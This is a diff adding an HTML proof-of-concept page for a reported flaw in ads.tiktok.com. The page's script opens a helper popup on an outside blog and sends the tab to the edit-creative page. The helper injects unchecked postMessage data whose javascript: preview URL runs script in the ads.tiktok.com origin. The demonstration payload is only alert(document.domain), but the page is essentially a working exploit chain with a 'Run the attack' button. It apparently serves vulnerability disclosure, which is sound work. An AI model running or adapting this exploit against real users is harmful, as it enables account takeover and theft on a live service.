@@ -1,0 +1,32 @@
+<!doctype html>
+<html>
+<head>
+<meta name="robots" content="noindex, nofollow">
+<meta charset="utf-8">
+<title>Finding 25901 PoC: ads.tiktok.com edit creative postMessage -> javascript: iframe XSS</title>
+<style>
+  body { font-family: sans-serif; margin: 20px; }
+  #log { white-space: pre-wrap; background: #f4f4f4; padding: 10px; border: 1px solid #ccc; }
+  button { font-size: 16px; padding: 8px 16px; }
+</style>
+</head>
+<body>
+<h1>Finding 25901 PoC: ads.tiktok.com postMessage injection -> javascript: instant-page iframe</h1>
+<p>Own test account only. Clicking the button opens a helper popup on this origin and navigates this tab to the ads.tiktok.com edit creative page. The helper posts the <code>sidebarAndCampaign</code> and <code>flowTokensFormData</code> window messages to this window. The edit page listens for them with no origin check. The injected creative has <code>creativeType: 103</code> and <code>pagePreviewUrl: "javascript:alert(document.domain)//"</code>, which the preview renders as an iframe src that runs in the ads.tiktok.com origin.</p>
+<button id="go">Run the attack</button>
+<div id="log"></div>
+<script>
+var HELPER = 'https://tanknight.blog/poc/p/us5j36ku7u/poc_25901_helper.html';
+var EDIT = 'https://ads.tiktok.com/i18n/creation/edit/creative?is_workflow=1&aadvid=7725318756934795265&campaign_id=1886123761950737&adgroup_id=1886123761950999&creative_id=abc&objective_type=1&newbie_enable_back=1&is_aco=0';
+var logEl = document.getElementById('log');
+function log(s) { logEl.textContent += new Date().toISOString().slice(11,23) + ' ' + s + '\n'; }
+document.getElementById('go').addEventListener('click', function () {
+  log('clicked: opening helper popup');
+  var h = window.open(HELPER, 'helper25901', 'width=520,height=420');
+  log('helper popup: ' + (h ? 'opened' : 'BLOCKED'));
+  log('navigating this tab to ' + EDIT);
+  location.href = EDIT;
+});
+</script>
+</body>
+</html>
